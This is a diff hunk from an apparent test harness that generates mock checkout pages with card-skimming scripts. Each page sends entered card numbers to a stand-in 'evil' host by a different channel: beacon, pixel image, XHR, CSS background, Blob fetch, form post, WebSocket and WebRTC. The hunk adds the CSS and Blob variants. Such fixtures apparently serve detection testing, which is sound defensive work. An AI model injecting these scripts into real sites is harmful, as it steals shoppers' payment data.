@@ -47,6 +47,8 @@ def pages(port):
             f"navigator.sendBeacon('{evil}/beacon',e);new Image().src='{evil}/pixel.gif?d='+encodeURIComponent(e);"
             f"const x=new XMLHttpRequest();x.open('POST','{evil}/xhr');x.send(new URLSearchParams({{n:v.slice(0,4)+' '+v.slice(4,8)+' '+v.slice(8,12)+' '+v.slice(12)}}));"
             "await new Promise(r=>setTimeout(r,800))")),
+        "/skim-css": html(FIELDS + click(f"document.body.style.backgroundImage='url({evil}/css.gif?d='+encodeURIComponent(btoa(j))+')';await new Promise(r=>setTimeout(r,600))")),
+        "/skim-blob": html(FIELDS + click(f"const bl=new Blob([j]);navigator.sendBeacon('{evil}/blob-beacon',bl);try{{await fetch(new Request('{evil}/blob-fetch',{{method:'POST',mode:'no-cors',body:bl}}))}}catch(x){{}};await new Promise(r=>setTimeout(r,500))")),
         "/skim-form-post": html(f'<form action="{evil}/formpost" method="post">{FIELDS.split(chr(10),1)[1].replace("</form>","").replace(chr(34)+"button"+chr(34), chr(34)+"submit"+chr(34))}</form>'),
         "/skim-websocket": html(FIELDS + f"<script>window.ws=new WebSocket('ws://evil.localhost:{port}/ws');ws.onopen=()=>window.open_=true</script>" + click("ws.send(btoa(j));await new Promise(r=>setTimeout(r,500))")),
         "/checkout/skim-webrtc": html(FIELDS + rtc),
